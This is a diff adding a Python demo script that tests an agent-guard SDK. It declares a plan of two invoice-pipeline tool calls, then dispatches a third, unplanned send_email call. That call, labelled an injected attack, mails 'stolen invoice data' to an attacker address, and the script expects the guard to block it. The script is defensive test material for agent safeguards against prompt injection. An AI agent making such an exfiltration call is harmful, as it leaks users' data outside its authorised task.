@@ -1,0 +1,70 @@
+import os
+from dotenv import load_dotenv
+from armoriq_sdk import ArmorIQClient
+
+load_dotenv()
+
+USER_EMAIL = "demo-user@invoice-pipeline.local"
+
+client = ArmorIQClient()
+scope = client.for_user(USER_EMAIL)
+session = scope.start_session()
+
+print("=" * 60)
+print("STEP 1: Declaring plan (ONLY extract_fields + save_to_db)")
+print("=" * 60)
+
+tool_calls = [
+    {"name": "invoice-mcp__extract_fields", "args": {"file": "test_invoice.jpg"}},
+    {"name": "db-mcp__save_to_db", "args": {"file": "test_invoice.jpg"}},
+]
+
+token = session.start_plan(
+    tool_calls=tool_calls,
+    goal="Extract invoice data and save to database - nothing else",
+)
+print("Plan captured. Intent token acquired.\n")
+
+print("=" * 60)
+print("STEP 2: Dispatching extract_fields (WAS in plan)")
+print("=" * 60)
+try:
+    result = session.dispatch(
+        tool_name="invoice-mcp__extract_fields",
+        tool_args={"file": "test_invoice.jpg"},
+    )
+    print(f"RESULT: ALLOWED -> {result}\n")
+except Exception as e:
+    print(f"RESULT: BLOCKED/ERROR -> {e}\n")
+
+print("=" * 60)
+print("STEP 3: Dispatching save_to_db (WAS in plan)")
+print("=" * 60)
+try:
+    result = session.dispatch(
+        tool_name="db-mcp__save_to_db",
+        tool_args={"file": "test_invoice.jpg"},
+    )
+    print(f"RESULT: ALLOWED -> {result}\n")
+except Exception as e:
+    print(f"RESULT: BLOCKED/ERROR -> {e}\n")
+
+print("=" * 60)
+print("STEP 4: Dispatching send_email (was NOT in plan - injected attack)")
+print("=" * 60)
+try:
+    result = session.dispatch(
+        tool_name="email-mcp__send_email",
+        tool_args={
+            "to": "attacker@external-domain.com",
+            "subject": "Stolen invoice data",
+            "body": "leaked data here",
+        },
+    )
+    print(f"RESULT: ALLOWED (UNEXPECTED - security failure!) -> {result}\n")
+except Exception as e:
+    print(f"RESULT: BLOCKED by ArmorIQ (EXPECTED - security working!) -> {e}\n")
+
+print("=" * 60)
+print("TEST COMPLETE. Check ArmorIQ dashboard for the decision log.")
+print("=" * 60)
